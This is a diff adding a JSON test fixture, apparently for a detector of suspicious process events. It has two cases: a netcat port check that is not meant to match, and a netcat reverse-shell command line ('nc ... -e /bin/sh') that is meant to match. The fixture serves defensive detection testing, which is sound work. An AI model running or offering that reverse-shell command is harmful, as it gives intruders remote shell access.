@@ -1,0 +1,16 @@
+[
+  {
+    "id": "shell",
+    "description": "Netcat with a shell",
+    "expected_match": true,
+    "payload": "{\"Image\": \"/usr/bin/nc\", \"CommandLine\": \"nc 127.0.0.1 4444 -e /bin/sh\"}",
+    "payload_hex": null
+  },
+  {
+    "id": "probe",
+    "description": "Netcat port check",
+    "expected_match": false,
+    "payload": "{\"Image\": \"/usr/bin/nc\", \"CommandLine\": \"nc -z 127.0.0.1 3000\"}",
+    "payload_hex": null
+  }
+]
